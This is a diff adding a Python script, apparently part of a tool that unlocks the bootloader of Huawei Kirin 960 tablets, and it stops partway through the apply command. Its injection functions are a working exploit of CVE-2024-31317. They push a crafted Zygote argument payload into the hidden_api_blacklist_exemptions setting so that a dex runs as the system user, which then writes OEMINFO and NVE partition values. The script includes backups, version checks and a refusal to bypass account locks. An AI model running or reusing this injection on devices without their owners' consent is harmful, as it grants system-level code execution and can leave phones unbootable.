@@ -1,0 +1,1262 @@
+#!/usr/bin/env python3
+# SPDX-License-Identifier: LicenseRef-MITNC-1.1
+# Rights-Reserved: TDM reserved under EU 2019/790 Art. 4(3), subject to LICENSE
+"""M5 Unlock — cross-platform (Windows / Linux / macOS) control script.
+
+Pure Python 3 standard library; calls adb / fastboot directly (no Bash, no WSL,
+no Git Bash).  Same commands and safety guards as the original shell version:
+
+  preflight        read-only adb checks (no injection, no changes)
+  backup           one read-only injection; backs up OEMINFO 95/98 and NVE[315]
+  plan             generate a 16-char code with a UTF-8-safe SHA-256
+  apply            write NVE[315] and OEMINFO[98] (requires backup + plan)
+  unlock           reboot to fastboot and run `fastboot oem unlock <code>`
+  verify           verify the unlocked state
+  rollback98       restore OEMINFO[98] from backup (before unlocking)
+  clean-settings   delete hidden_api_blacklist_exemptions and verify it is null
+  status           show local backup/plan state
+
+Safety rules baked in:
+  * every write path requires OEMINFO 95 == 0 (Huawei account signed out and
+    Find My Phone disabled); there is no code path that writes OEMINFO 95
+  * backup is mandatory before plan/apply; apply re-checks OEMINFO 98 and
+    NVE[315] against the backup hashes on the device before writing
+  * one injection per boot (enforced with boot_id)
+  * hidden_api_blacklist_exemptions is deleted on-device and from the host,
+    then verified to read back as null/empty
+  * unsupported platforms / SDK > 28 / patch >= 2024-06 / untested models are
+    blocked by default
+
+License: MITNC-1.1 (MIT + No Capture License 1.1), see LICENSE.
+"""
+
+from __future__ import annotations
+
+import argparse
+import hashlib
+import os
+import re
+import shutil
+import subprocess
+import sys
+import tempfile
+import time
+from datetime import datetime, timezone
+from pathlib import Path
+
+REPO_DIR = Path(__file__).resolve().parent.parent
+SCRIPTS_DIR = Path(__file__).resolve().parent
+
+# Globals filled from CLI / device discovery.
+ADB_BIN = None
+FB_BIN = None
+ADB_SERIAL = None
+HW_SERIAL = None
+STATE_KEY = None
+STATE_DIR = None
+DEV_STATE = None
+DEX_FILE = None
+TMP_DIR = None
+ASSUME_YES = False
+ALLOW_UNTESTED = False
+ALLOW_UNTESTED_WRITE = False
+ACCEPT_NVE_UNRECOVERABLE = False
+
+
+# ------------------------------------------------------------------ output
+
+def info(msg: str) -> None:
+    print(f"[*] {msg}", flush=True)
+
+
+def ok(msg: str) -> None:
+    print(f"[+] {msg}", flush=True)
+
+
+def warn(msg: str) -> None:
+    print(f"[!] {msg}", file=sys.stderr, flush=True)
+
+
+def err(msg: str) -> None:
+    print(f"[x] {msg}", file=sys.stderr, flush=True)
+
+
+def die(msg: str, code: int = 1):
+    err(msg)
+    raise SystemExit(code)
+
+
+# ------------------------------------------------------------- subprocess
+
+def run_cmd(cmd, timeout=None):
+    """Run a command list; return (rc, stdout, stderr) as decoded text."""
+    try:
+        p = subprocess.run(
+            [str(x) for x in cmd],
+            stdout=subprocess.PIPE,
+            stderr=subprocess.PIPE,
+            timeout=timeout,
+        )
+    except FileNotFoundError:
+        die(f"找不到可执行文件：{cmd[0]}。请安装 Android platform-tools 并把 adb/fastboot 加入 PATH，"
+            f"或用环境变量 ADB=/path/to/adb、FASTBOOT=/path/to/fastboot 指定。")
+    except subprocess.TimeoutExpired:
+        return 124, "", "timeout"
+    except OSError as e:
+        die(f"无法执行 {cmd[0]}：{e}")
+    return (p.returncode,
+            p.stdout.decode("utf-8", "replace"),
+            p.stderr.decode("utf-8", "replace"))
+
+
+def get_adb():
+    global ADB_BIN
+    if ADB_BIN is None:
+        ADB_BIN = os.environ.get("ADB") or shutil.which("adb")
+    if not ADB_BIN:
+        die("未找到 adb。请安装 Android platform-tools 并把 adb 加入 PATH，"
+            "或设置环境变量 ADB=/path/to/adb（Windows 为 adb.exe）。")
+    return ADB_BIN
+
+
+def get_fastboot():
+    global FB_BIN
+    if FB_BIN is None:
+        FB_BIN = os.environ.get("FASTBOOT") or shutil.which("fastboot")
+    if not FB_BIN:
+        die("未找到 fastboot。请安装 Android platform-tools 并把 fastboot 加入 PATH，"
+            "或设置环境变量 FASTBOOT=/path/to/fastboot（Windows 为 fastboot.exe）。")
+    return FB_BIN
+
+
+def adb(*args, timeout=None):
+    return run_cmd([get_adb(), "-s", ADB_SERIAL, *args], timeout=timeout)
+
+
+def adb_out(*args):
+    rc, out, errout = adb(*args)
+    return out.strip()
+
+
+def fb(*args, timeout=None):
+    return run_cmd([get_fastboot(), "-s", HW_SERIAL, *args], timeout=timeout)
+
+
+def list_adb_devices():
+    if not (os.environ.get("ADB") or shutil.which("adb")):
+        return []
+    rc, out, _ = run_cmd([get_adb(), "devices"])
+    devs = []
+    for line in out.splitlines()[1:]:
+        parts = line.split()
+        if len(parts) >= 2 and parts[1] == "device":
+            devs.append(parts[0])
+    return devs
+
+
+def list_fastboot_devices():
+    if not (os.environ.get("FASTBOOT") or shutil.which("fastboot")):
+        return []
+    rc, out, _ = run_cmd([get_fastboot(), "devices"])
+    devs = []
+    for line in out.splitlines():
+        parts = line.split()
+        if len(parts) >= 2 and "fastboot" in parts[1]:
+            devs.append(parts[0])
+    return devs
+
+
+# ---------------------------------------------------------------- helpers
+
+def sanitize(s: str) -> str:
+    return re.sub(r"[^A-Za-z0-9._-]", "_", s)
+
+
+def sha256_hex(data: bytes) -> str:
+    return hashlib.sha256(data).hexdigest()
+
+
+def sha256_file(path) -> str:
+    h = hashlib.sha256()
+    with open(path, "rb") as f:
+        for chunk in iter(lambda: f.read(65536), b""):
+            h.update(chunk)
+    return h.hexdigest()
+
+
+def chmod_private(path, mode=0o600):
+    try:
+        os.chmod(path, mode)
+    except OSError:
+        pass
+
+
+def write_text_lf(path, text: str, mode=None):
+    path = Path(path)
+    with open(path, "w", encoding="utf-8", newline="\n") as f:
+        f.write(text)
+    if mode is not None:
+        chmod_private(path, mode)
+
+
+def kv_get(path, key: str) -> str:
+    try:
+        with open(path, "r", encoding="utf-8", errors="replace") as f:
+            for line in f:
+                line = line.rstrip("\r\n")
+                if line.startswith(key + "="):
+                    return line.split("=", 1)[1]
+    except OSError:
+        pass
+    return ""
+
+
+def parse_kv(text: str) -> dict:
+    d = {}
+    for line in text.splitlines():
+        line = line.rstrip("\r")
+        if "=" in line:
+            k, v = line.split("=", 1)
+            if k not in d:
+                d[k] = v
+    return d
+
+
+def utf8_roundtrip_safe(b: bytes) -> bool:
+    """Strict check matching gen-code.py and M5Unlock.utf8RoundTripSafe()."""
+    if len(b) != 32:
+        return False
+    i = 0
+    n = len(b)
+    while i < n:
+        c = b[i]
+        if c == 0:
+            return False
+        if 0x01 <= c <= 0x7F:
+            k = 1
+        elif 0xC2 <= c <= 0xDF:
+            k = 2
+        elif 0xE0 <= c <= 0xEF:
+            k = 3
+        else:
+            return False
+        if i + k > n:
+            return False
+        for j in range(1, k):
+            if not (0x80 <= b[i + j] <= 0xBF):
+                return False
+        if k == 3:
+            b1 = b[i + 1]
+            if c == 0xE0 and b1 < 0xA0:
+                return False
+            if c == 0xED and b1 >= 0xA0:
+                return False
+        i += k
+    try:
+        return b.decode("utf-8").encode("utf-8") == b
+    except UnicodeError:
+        return False
+
+
+def confirm_yes(prompt: str):
+    if ASSUME_YES:
+        return
+    try:
+        ans = input(prompt)
+    except EOFError:
+        ans = ""
+    if ans != "YES":
+        die("已取消（需要完整输入大写 YES）。")
+
+
+# ------------------------------------------------------- device / state
+
+def default_state_dir() -> Path:
+    if os.name == "nt":
+        base = os.environ.get("LOCALAPPDATA") or str(Path.home())
+        return Path(base) / "m5-unlock"
+    xdg = os.environ.get("XDG_STATE_HOME")
+    if xdg:
+        return Path(xdg) / "m5-unlock"
+    return Path.home() / ".local" / "state" / "m5-unlock"
+
+
+def resolve_adb_device():
+    global ADB_SERIAL, HW_SERIAL, STATE_KEY
+    if not (os.environ.get("ADB") or shutil.which("adb")):
+        get_adb()  # die with a clear "adb not found" message
+    if not ADB_SERIAL:
+        devs = list_adb_devices()
+        if not devs:
+            die("未发现处于 adb 模式的设备。请连接设备并打开 USB 调试（或先运行 adb devices 检查）。")
+        if len(devs) > 1:
+            err("发现多台 adb 设备：")
+            for d in devs:
+                print(f"    {d}", file=sys.stderr)
+            die("请用 -s <序列号> 指定目标设备，避免误操作。")
+        ADB_SERIAL = devs[0]
+    rc, out, errout = adb("get-state")
+    st = out.strip()
+    if st != "device":
+        die(f"设备 {ADB_SERIAL} 不在 adb device 状态（当前：{st or '无响应'}）。")
+
+    hw = adb_out("shell", "getprop", "ro.serialno")
+    if not hw or ":" in hw:
+        hw = adb_out("shell", "getprop", "ro.boot.serialno")
+    if not hw or ":" in hw:
+        hw = ADB_SERIAL
+    HW_SERIAL = hw
+    STATE_KEY = sanitize(HW_SERIAL)
+
+
+def resolve_fastboot_device():
+    global HW_SERIAL, STATE_KEY
+    devs = list_fastboot_devices()
+    if HW_SERIAL and HW_SERIAL in devs:
+        return
+    if ADB_SERIAL and ":" not in ADB_SERIAL and ADB_SERIAL in devs:
+        HW_SERIAL = ADB_SERIAL
+        STATE_KEY = sanitize(HW_SERIAL)
+        return
+    if len(devs) == 1:
+        HW_SERIAL = devs[0]
+        STATE_KEY = sanitize(HW_SERIAL)
+        return
+    if not devs:
+        die("未发现 fastboot 设备。请确认设备已进入 bootloader（音量下 + 电源）。")
+    err("发现多台 fastboot 设备：")
+    for d in devs:
+        print(f"    {d}", file=sys.stderr)
+    die("请用 -s <序列号> 指定目标设备。")
+
+
+def ensure_state_dirs():
+    global DEV_STATE
+    if STATE_DIR is None:
+        die("内部错误：STATE_DIR 未初始化")
+    STATE_DIR.mkdir(parents=True, exist_ok=True)
+    chmod_private(STATE_DIR, 0o700)
+    DEV_STATE = STATE_DIR / STATE_KEY
+    DEV_STATE.mkdir(parents=True, exist_ok=True)
+    chmod_private(DEV_STATE, 0o700)
+
+
+def latest_backup_dir():
+    if not DEV_STATE:
+        return None
+    f = DEV_STATE / "latest_backup"
+    if not f.exists():
+        return None
+    name = f.read_text(encoding="utf-8", errors="replace").strip()
+    d = DEV_STATE / name
+    return d if d.is_dir() else None
+
+
+def prop(key: str) -> str:
+    return adb_out("shell", "getprop", key)
+
+
+# -------------------------------------------------------------- injection
+
+def ensure_dex(dex_arg=None):
+    global DEX_FILE
+    if dex_arg:
+        p = Path(dex_arg).expanduser()
+        if not p.is_file():
+            die(f"指定的 dex 不存在：{p}")
+        DEX_FILE = p
+        return
+    candidates = [REPO_DIR / "build" / "m5unlock.dex",
+                  REPO_DIR / "prebuilt" / "m5unlock.dex"]
+    for p in candidates:
+        if p.is_file() and p.stat().st_size > 0:
+            DEX_FILE = p
+            return
+    die("未找到设备端 payload（prebuilt/m5unlock.dex 或 build/m5unlock.dex）。"
+        "请运行 `python scripts/build_dex.py` 重新编译，或用 --dex 指定文件。")
+
+
+def make_payload(dev_cmd: str) -> str:
+    if "\n" in dev_cmd or "\r" in dev_cmd:
+        raise ValueError("device command must be single-line")
+    raw = [
+        "--setuid=1000",
+        "--setgid=1000",
+        "--setgroups=3003",
+        "--runtime-args",
+        "--seinfo=platform",
+        "--runtime-flags=1",
+        "--nice-name=m5unlock",
+        "--invoke-with",
+        dev_cmd + " #",
+    ]
+    return "LClass1;->method1(\n" + "\n".join([str(len(raw))] + raw)
+
+
+def clean_settings_host() -> bool:
+    for _ in range(5):
+        adb("shell", "settings", "delete", "global", "hidden_api_blacklist_exemptions")
+        rc, out, _ = adb("shell", "settings", "get", "global", "hidden_api_blacklist_exemptions")
+        val = out.strip()
+        if val in ("", "null"):
+            return True
+        time.sleep(1)
+    return False
+
+
+def inject_and_collect(subcmd: str, args_list, dex_arg=None):
+    """Run one M5Unlock subcommand in system_app via CVE-2024-31317.
+
+    Returns the captured device output as text, or None on failure.
+    Enforces one injection per boot and always attempts settings cleanup.
+    """
+    ensure_dex(dex_arg)
+    boot_id = adb_out("shell", "cat", "/proc/sys/kernel/random/boot_id")
+    if not boot_id:
+        die("读取 boot_id 失败，设备可能已断开。")
+
+    last_file = DEV_STATE / "last_inject_boot_id"
+    last = last_file.read_text(encoding="utf-8", errors="replace").strip() if last_file.exists() else ""
+    if last and last == boot_id:
+        die("本次开机已经注入过一次（一个 boot 只有一次注入机会）。"
+            f"请先重启设备：{os.path.basename(get_adb())} -s {ADB_SERIAL} reboot，等开机后再运行。")
+
+    tag = f"{int(time.time())}_{os.getpid()}"
+    outfile = f"m5out_{tag}.txt"
+    remote_payload = f"/data/local/tmp/m5_payload_{tag}.txt"
+    remote_trigger = f"/data/local/tmp/m5_inject_{tag}.sh"
+    remote_out = f"/data/anr/{outfile}"
+    remote_tmp = remote_out + ".tmp"
+    local_out = Path(TMP_DIR) / outfile
+
+    args_str = " ".join([subcmd] + [str(a) for a in args_list])
+    # Run the dex into .tmp, chmod 644 and atomically move into place, then
+    # best-effort delete the injected setting before returning.
+    dev_cmd = (
+        "cd /data/local/tmp && CLASSPATH=/data/local/tmp/m5unlock.dex "
+        f"/system/bin/app_process /system/bin M5Unlock {args_str} > {remote_tmp} 2>&1; "
+        f"/system/bin/chmod 644 {remote_tmp} 2>/dev/null; "
+        f"/system/bin/mv {remote_tmp} {remote_out} 2>/dev/null; "
+        "/system/bin/settings delete global hidden_api_blacklist_exemptions >/dev/null 2>&1"
+    )
+    local_payload = Path(TMP_DIR) / f"payload_{tag}.txt"
+    write_text_lf(local_payload, make_payload(dev_cmd))
+
+    # Device-side trigger script: pushed as a file with LF endings, so Windows
+    # quoting never has to survive adb.exe -> device sh.
+    trigger = "\n".join([
+        "#!/system/bin/sh",
+        "settings delete global hidden_api_blacklist_exemptions",
+        "am force-stop com.android.settings",
+        "settings put global hidden_api_blacklist_exemptions warm1",
+        "sleep 1",
+        f'settings put global hidden_api_blacklist_exemptions "$(cat {remote_payload})"',
+        "sleep 1",
+        "am start -a android.settings.SETTINGS",
+    ]) + "\n"
+    local_trigger = Path(TMP_DIR) / f"trigger_{tag}.sh"
+    write_text_lf(local_trigger, trigger)
+
+    info("推送 payload 与 dex 到设备 ...")
+    rc, _, e = adb("push", str(DEX_FILE), "/data/local/tmp/m5unlock.dex")
+    if rc != 0:
+        die(f"推送 dex 失败：{e.strip()}")
+    adb("shell", "chmod", "644", "/data/local/tmp/m5unlock.dex")
+    rc, _, e = adb("push", str(local_payload), remote_payload)
+    if rc != 0:
+        die(f"推送 payload 失败：{e.strip()}")
+    adb("shell", "chmod", "644", remote_payload)
+    rc, _, e = adb("push", str(local_trigger), remote_trigger)
+    if rc != 0:
+        die(f"推送触发脚本失败：{e.strip()}")
+    adb("shell", "chmod", "644", remote_trigger)
+
+    cur = adb_out("shell", "settings", "get", "global", "hidden_api_blacklist_exemptions")
+    if cur and cur != "null":
+        warn("检测到残留的 hidden_api_blacklist_exemptions，先清理 ...")
+        if not clean_settings_host():
+            die("无法清理残留的 hidden_api_blacklist_exemptions；为避免卡开机，已中止。请手动检查后再试。")
+
+    info("注入（CVE-2024-31317）... 本次开机仅此一次")
+    # The injection opportunity is consumed as soon as the payload is accepted.
+    write_text_lf(last_file, boot_id, 0o600)
+    adb("shell", "sh", remote_trigger)
+
+    wait_secs = int(os.environ.get("INJECT_WAIT", "45"))
+    waited = 0
+    got = False
+    while waited < wait_secs:
+        rc, out, _ = adb("shell", f"test -f {remote_out} && echo YES")
+        if "YES" in out:
+            got = True
+            break
+        time.sleep(1)
+        waited += 1
+
+    clean_ok = clean_settings_host()
+    adb("shell", "rm", "-f", remote_payload, remote_trigger)
+    if got:
+        adb("pull", remote_out, str(local_out))
+        adb("shell", "rm", "-f", remote_out, remote_tmp)
+
+    if not clean_ok:
+        err("================================================================")
+        err("严重：hidden_api_blacklist_exemptions 未能清理！")
+        err("重启前必须手动清理，否则设备可能卡在开机动画：")
+        err(f"  {os.path.basename(get_adb())} -s {ADB_SERIAL} shell settings delete global hidden_api_blacklist_exemptions")
+        err(f"  {os.path.basename(get_adb())} -s {ADB_SERIAL} shell settings get global hidden_api_blacklist_exemptions   # 必须是 null")
+        err("若无法清理，请先阅读 docs/RECOVERY.md，不要重启。")
+        err("================================================================")
+        return None
+
+    if not got or not local_out.exists() or local_out.stat().st_size == 0:
+        err(f"未在 {wait_secs} 秒内获取到设备输出（{remote_out}）。")
+        err("可能原因：系统已修复 CVE-2024-31317、HAL 不可用，或设备已断开。")
+        err("hidden_api_blacklist_exemptions 已清理。建议重启设备后重试。")
+        return None
+    return local_out.read_text(encoding="utf-8", errors="replace")
+
+
+# -------------------------------------------------------------- preflight
+
+def do_preflight():
+    device = prop("ro.product.device")
+    model = prop("ro.product.model")
+    platform = prop("ro.board.platform")
+    sdk = prop("ro.build.version.sdk")
+    release = prop("ro.build.version.release")
+    patch = prop("ro.build.version.security_patch")
+    display = prop("ro.build.display.id")
+    hw_display = prop("ro.huawei.build.display.id")
+    base_ver = prop("ro.comp.hl.product_base_version")
+    emui = prop("ro.build.version.emui")
+    harmony = prop("hw_sc.build.platform.version") or prop("ro.build.version.harmony")
+    boot_locked = prop("ro.boot.flash.locked")
+    vbstate = prop("ro.boot.verifiedbootstate")
+    rc, out, _ = adb("shell", "ls", "/dev/block/by-name/")
+    partitions = set(out.replace("\r", "").split())
+
+    lines = [
+        "== M5 Unlock preflight ==",
+        f"adb_serial={ADB_SERIAL}",
+        f"hw_serial={HW_SERIAL}",
+        f"device={device}",
+        f"model={model}",
+        f"platform={platform}",
+        f"android_release={release}",
+        f"sdk={sdk}",
+        f"display_id={display}",
+    ]
+    if hw_display:
+        lines.append(f"hw_display_id={hw_display}")
+    if base_ver:
+        lines.append(f"product_base_version={base_ver}")
+    lines.extend([
+        f"emui={emui}",
+        f"harmony={harmony}",
+        f"security_patch={patch}",
+        f"flash_locked={boot_locked}",
+        f"verifiedbootstate={vbstate}",
+    ])
+
+    if boot_locked == "0" or vbstate in ("orange", "yellow"):
+        lines.append("[!] 设备已经解锁（flash.locked=%s, verifiedbootstate=%s），无需运行解锁流程。" % (boot_locked, vbstate))
+        lines.append("PREFLIGHT=ALREADY_UNLOCKED")
+        return 2, "\n".join(lines)
+
+    fail = False
+    untested = False
+    if platform != "hi3660":
+        lines.append("[x] 不支持的平台：%s。本工具只适用于麒麟 960（hi3660）。麒麟 710/970/980 等平台不支持。" % platform)
+        fail = True
+    if not (sdk.isdigit() and int(sdk) <= 28):
+        lines.append(f"[x] Android SDK={sdk}（需要 <= 28）。EMUI 10+ / HarmonyOS 3+ / 第三方 ROM 不支持。")
+        fail = True
+    major = release.split(".")[0]
+    if not (major.isdigit() and int(major) <= 9):
+        lines.append(f"[x] Android 版本 {release} 不受支持（需要 Android 9 或更低）。")
+        fail = True
+    joined = f" {display} {hw_display} {base_ver} {emui} {harmony} "
+    bad_markers = ["EmotionUI_10", "EmotionUI_11", "EmotionUI_12", "EmotionUI_13",
+                   "MagicOS", "HarmonyOS_3", "HarmonyOS_4", "HarmonyOS 3", "HarmonyOS 4"]
+    if any(m in joined for m in bad_markers):
+        lines.append(f"[x] 检测到 EMUI 10+ / HarmonyOS 3+ 特征（display={display} hw_display={hw_display} emui={emui} harmony={harmony}）。不支持。")
+        fail = True
+    m = re.match(r"^(\d+)\.", harmony)
+    if m and int(m.group(1)) >= 3:
+        lines.append(f"[x] 检测到 HarmonyOS {harmony}（需要 HarmonyOS 2.x 或 EMUI 9.x）。不支持。")
+        fail = True
+
+    m = re.match(r"^(\d{4})-(\d{2})-(\d{2})$", patch)
+    if m:
+        p = int(m.group(1) + m.group(2) + m.group(3))
+        if p >= 20240601:
+            lines.append(f"[x] 安全补丁日期 {patch} >= 2024-06：CVE-2024-31317 可能已修复，不支持。")
+            fail = True
+    else:
+        lines.append(f"[!] 无法读取安全补丁日期（'{patch}'），仅作警告。")
+
+    if not partitions:
+        lines.append("[x] 无法列举 /dev/block/by-name/（可能权限受限或分区路径不同）。")
+        fail = True
+    else:
+        missing = False
+        for p in ["kernel", "recovery_ramdisk", "recovery_vendor", "recovery_vbmeta",
+                  "vbmeta", "oeminfo", "nvme", "frp", "misc"]:
+            if p not in partitions:
+                lines.append(f"[x] 缺少分区：{p}（分区名不符合本方案预期）")
+                missing = True
+        if missing:
+            fail = True
+        else:
+            lines.append("partitions=ok")
+        for p in ["boot", "recovery", "super"]:
+            if p in partitions:
+                lines.append(f"[!] 检测到分区 {p}（SHT-AL09 原厂布局通常没有该分区，请确认机型）。")
+
+    if (device == "HWSHT" and model == "SHT-AL09"
+            and any("2.0.0.230" in v for v in (display, hw_display, base_ver))):
+        lines.append("tested_model=yes (SHT-AL09 / HWSHT, 端到端实测底座 HarmonyOS 2.0.0.230)")
+    else:
+        lines.append("tested_model=no (仅原厂 SHT-AL09 / HWSHT + HarmonyOS 2.0.0.230 实测；其他版本/机型或非原厂系统属于未实测范围)")
+        untested = True
+
+    if fail:
+        lines.append("PREFLIGHT=FAIL")
+        return 1, "\n".join(lines)
+    lines.append("PREFLIGHT=PASS")
+    if untested:
+        lines.append("UNTESTED_MODEL=1")
+    return 0, "\n".join(lines)
+
+
+def run_preflight_saved():
+    rc, report = do_preflight()
+    print(report, flush=True)
+    write_text_lf(DEV_STATE / "preflight.txt", report + "\n", 0o600)
+    return rc, report
+
+
+# --------------------------------------------------------------- commands
+
+def cmd_preflight(args):
+    resolve_adb_device()
+    ensure_state_dirs()
+    rc, _ = run_preflight_saved()
+    return rc
+
+
+def cmd_backup(args):
+    resolve_adb_device()
+    ensure_state_dirs()
+    rc, report = run_preflight_saved()
+    if rc == 2:
+        die("设备已经解锁，无需备份解锁流程。")
+    if rc != 0:
+        die("只读预检未通过，已中止。")
+    if "UNTESTED_MODEL=1" in report and not ALLOW_UNTESTED:
+        die("未实测机型。只读预检已完成；如要参与只读 HAL 数据采集，请加 --allow-untested（仍有注入风险）。")
+
+    info("开始只读 HAL 读取（会消耗本次开机的唯一一次注入机会）...")
+    out = inject_and_collect("readall", [], dex_arg=args.dex)
+    if out is None:
+        return 1
+    kv = parse_kv(out)
+
+    v95 = kv.get("OEMINFO95_HEX", "")
+    v98len = kv.get("OEMINFO98_LEN", "")
+    v98hex = kv.get("OEMINFO98_HEX", "")
+    v98sha = kv.get("OEMINFO98_SHA256", "")
+    n315status = kv.get("NVE315_STATUS", "")
+    n315hex = kv.get("NVE315_HEX", "")
+    n315len = kv.get("NVE315_LEN", "")
+    n315err = kv.get("NVE315_ERROR", "")
+    boot_id = kv.get("BOOT_ID") or adb_out("shell", "cat", "/proc/sys/kernel/random/boot_id")
+
+    if not v95:
+        err(f"读取 OEMINFO 95 失败：{kv.get('OEMINFO95_ERROR', '')}")
+        err("请确认 HAL 可用后重试。")
+        return 1
+    if not re.fullmatch(r"0+", v95):
+        err(f"OEMINFO 95 = {v95}（非 0）：设备仍处于“查找设备/华为账号”状态。")
+        err("请先在设备上退出华为账号并关闭“查找设备”，再重新运行 backup。")
+        err("本工具不会、也不能绕过账号锁。")
+        return 1
+    if v98len != "512" or len(v98hex) != 1024:
+        err(f"OEMINFO 98 读取异常（len={v98len} hex_len={len(v98hex)}）。已中止。")
+        return 1
+    try:
+        calc98 = sha256_hex(bytes.fromhex(v98hex))
+    except ValueError:
+        err("OEMINFO 98 十六进制数据非法。已中止。")
+        return 1
+    if calc98 != v98sha:
+        err(f"OEMINFO 98 自校验失败（{calc98} != {v98sha}）。已中止。")
+        return 1
+
+    if n315status == "OK":
+        if len(n315hex) != 64:
+            warn(f"NVE[315] 读取长度异常（hex_len={len(n315hex)}, len={n315len}），按不可读记录。")
+            n315status = "UNREADABLE"
+            n315err = f"unexpected length {len(n315hex)}"
+            n315hex = ""
+    else:
+        n315status = "UNREADABLE"
+
+    bdir = DEV_STATE / ("backup-" + datetime.now(timezone.utc).strftime("%Y%m%d-%H%M%S"))
+    bdir.mkdir(parents=True, exist_ok=True)
+    chmod_private(bdir, 0o700)
+    write_text_lf(bdir / "oeminfo95.hex", v95, 0o600)
+    with open(bdir / "oeminfo98.bin", "wb") as f:
+        f.write(bytes.fromhex(v98hex))
+    chmod_private(bdir / "oeminfo98.bin", 0o600)
+    write_text_lf(bdir / "oeminfo98.hex", v98hex, 0o600)
+    if n315status == "OK":
+        write_text_lf(bdir / "nve315.hex", n315hex, 0o600)
+    else:
+        write_text_lf(bdir / "nve315.unreadable", n315err or "unreadable", 0o600)
+    write_text_lf(bdir / "readall.out", out, 0o600)
+    write_text_lf(bdir / "preflight.txt", report + "\n", 0o600)
+    manifest = "\n".join([
+        f"created_utc={datetime.now(timezone.utc).strftime('%Y-%m-%dT%H:%M:%SZ')}",
+        f"hw_serial={HW_SERIAL}",
+        f"adb_serial={ADB_SERIAL}",
+        f"boot_id={boot_id}",
+        f"device={kv.get('DEVICE', '')}",
+        f"model={kv.get('MODEL', '')}",
+        f"platform={kv.get('PLATFORM', '')}",
+        f"sdk={kv.get('SDK', '')}",
+        f"display_id={kv.get('DISPLAY_ID', '')}",
+        f"oeminfo95_hex={v95}",
+        f"oeminfo98_len={v98len}",
+        f"oeminfo98_sha256={v98sha}",
+        f"nve315_status={n315status}",
+        f"nve315_hex={n315hex}",
+        f"nve315_error={n315err}",
+        f"dex_sha256={sha256_file(DEX_FILE)}",
+    ]) + "\n"
+    write_text_lf(bdir / "manifest.txt", manifest, 0o600)
+    write_text_lf(DEV_STATE / "latest_backup", bdir.name, 0o600)
+
+    ok(f"备份完成：{bdir}")
+    print(f"  OEMINFO 95   : {v95}")
+    print(f"  OEMINFO 98   : 512 bytes, sha256={v98sha}")
+    if n315status == "OK":
+        print(f"  NVE[315]     : 32 bytes, hex={n315hex}")
+    else:
+        warn(f"NVE[315] 原值不可读（非 UTF-8 二进制）：{n315err}")
+        warn("这说明原值无法通过当前 HAL 文本通道写回。解锁成功后无需恢复；")
+        warn("若中途放弃，OEMINFO 98 可用 rollback98 恢复，NVE[315] 会保留为你写入的新码摘要。")
+        warn("继续 apply 时需加 --accept-nve-unrecoverable。")
+    print()
+    info("下一步：重启设备（一次开机只能注入一次），开机后运行 plan 与 apply：")
+    print(f"  {os.path.basename(get_adb())} -s {ADB_SERIAL} reboot")
+    print("  python scripts/m5-unlock.py plan")
+    print("  python scripts/m5-unlock.py apply")
+    return 0
+
+
+def cmd_plan(args):
+    resolve_adb_device()
+    ensure_state_dirs()
+    bdir = latest_backup_dir()
+    if not bdir:
+        die("未找到备份。请先运行 backup。")
+    if (DEV_STATE / "apply.ok").exists():
+        die("apply 已成功执行过，不能重新生成解锁码（避免与已写入 NVE[315] 的码不一致）。")
+    codefile = DEV_STATE / "code.txt"
+    if codefile.exists():
+        info(f"复用已生成的解锁码：{codefile}（如需更换请先手动删除该文件）")
+    else:
+        info("正在生成 16 字符解锁码并搜索 UTF-8 安全的 SHA-256（通常几秒到几十秒）...")
+        rc, out, errout = run_cmd([sys.executable, str(SCRIPTS_DIR / "gen-code.py"),
+                                   "--out", str(codefile), "--quiet"])
+        if rc != 0:
+            die(f"生成解锁码失败：{errout.strip() or out.strip()}")
+        chmod_private(codefile, 0o600)
+    code = kv_get(codefile, "CODE")
+    sha = kv_get(codefile, "SHA256")
+    if len(code) != 16 or len(sha) != 64:
+        die("code.txt 格式异常。")
+    ok(f"解锁码已就绪（保存在本机 {codefile}，请勿泄露/丢失）")
+    print(f"  CODE   = {code}")
+    print(f"  SHA256 = {sha}")
+    nstatus = kv_get(bdir / "manifest.txt", "nve315_status")
+    if nstatus != "OK":
+        warn("备份记录显示 NVE[315] 原值不可读；apply 时需要加 --accept-nve-unrecoverable。")
+    print()
+    info("下一步：apply（会写入 NVE[315] 与 OEMINFO[98]）")
+    return 0
+
+
+def cmd_apply(args):
+    resolve_adb_device()
+    ensure_state_dirs()
+    bdir = latest_backup_dir()
+    if not bdir:
+        die("未找到备份。请先运行 backup。")
+    codefile = DEV_STATE / "code.txt"
+    if not codefile.exists():
+        die("未找到解锁码。请先运行 plan。")
+    if (DEV_STATE / "apply.ok").exists():
+        first = (DEV_STATE / "apply.ok").read_text(encoding="utf-8", errors="replace").splitlines()
+        ok(f"apply 已经完成过：{first[0] if first else ''}")
+        print("如需继续请运行 unlock。")
+        return 0
+
+    rc, report = run_preflight_saved()
+    if rc == 2:
+        die("设备已经解锁，无需 apply。")
+    if rc != 0:
+        die("只读预检未通过，已中止。")
+    if "UNTESTED_MODEL=1" in report and not ALLOW_UNTESTED_WRITE:
+        die("未实测机型：写入默认禁止。确认风险自担并继续请加 --allow-untested-write。")
+
+    manifest = bdir / "manifest.txt"
+    sha98 = kv_get(manifest, "oeminfo98_sha256")
+    nstatus = kv_get(manifest, "nve315_status")
+    nhex = kv_get(manifest, "nve315_hex")
+    nerr = kv_get(manifest, "nve315_error")
+    b_boot = kv_get(manifest, "boot_id")
+    code = kv_get(codefile, "CODE")
+    sha = kv_get(codefile, "SHA256")
+    if len(sha98) != 64 or len(code) != 16 or len(sha) != 64:
+        die("备份或解锁码文件不完整。")
+
+    calc_sha = sha256_hex(code.encode("ascii")).upper()
+    if calc_sha != sha.upper():
+        die("code.txt 中的 SHA256 与解锁码不匹配，已中止。")
+    try:
+        digest = bytes.fromhex(sha)
+    except ValueError:
+        die("code.txt 中的 SHA256 非法，已中止。")
+    if not utf8_roundtrip_safe(digest):
+        die("解锁码的 SHA-256 不满足 UTF-8 安全条件，已中止。")
+
+    if nstatus == "OK" and len(nhex) == 64:
+        nve_mode = "hex"
+        nve_arg = nhex
+    else:
+        nve_mode = "unreadable"
+        nve_arg = "-"
+        if not ACCEPT_NVE_UNRECOVERABLE:
+            err(f"备份记录显示 NVE[315] 原值不可读（非 UTF-8 二进制：{nerr}）。")
+            err("当前 HAL 文本通道无法把它读回或写回；解锁成功后无需恢复，但中止时无法还原。")
+            err("确认接受这一点并继续，请加 --accept-nve-unrecoverable 重新运行 apply。")
+            return 1
+
+    cur_boot = adb_out("shell", "cat", "/proc/sys/kernel/random/boot_id")
+    last_file = DEV_STATE / "last_inject_boot_id"
